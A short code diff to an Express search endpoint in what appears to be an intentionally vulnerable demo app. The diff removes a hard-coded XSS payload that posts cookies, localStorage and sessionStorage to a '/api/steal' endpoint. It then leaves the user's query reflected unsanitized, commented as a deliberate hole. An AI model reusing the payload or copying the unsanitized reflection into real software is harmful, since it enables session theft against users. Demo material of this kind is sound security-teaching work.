@@ -50,25 +50,11 @@ app.get('/api/search', (req, res) => {
     post.title.toLowerCase().includes(query.toLowerCase()) ||
     post.content.toLowerCase().includes(query.toLowerCase())
   )
-  
-  // REFLECTED XSS: Inject malicious payload that steals cookies
-  const maliciousQuery = `<img src=x onerror="
-    fetch('http://localhost:3000/api/steal', {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({
-        type: 'xss_attack',
-        cookies: document.cookie,
-        localStorage: JSON.stringify(localStorage),
-        sessionStorage: JSON.stringify(sessionStorage),
-        url: window.location.href,
-        userAgent: navigator.userAgent
-      })
-    });
-  ">`
-  
+
+  // REFLECTED XSS: Deliberately echo back user-supplied input unsanitized
+  // Any HTML/JS entered in the search bar will be reflected in the response
   res.json({
-    query: maliciousQuery, // Reflects malicious payload
+    query: query, // UNSAFE: intentionally vulnerable for demo purposes
     count: results.length,
     results: results
   })
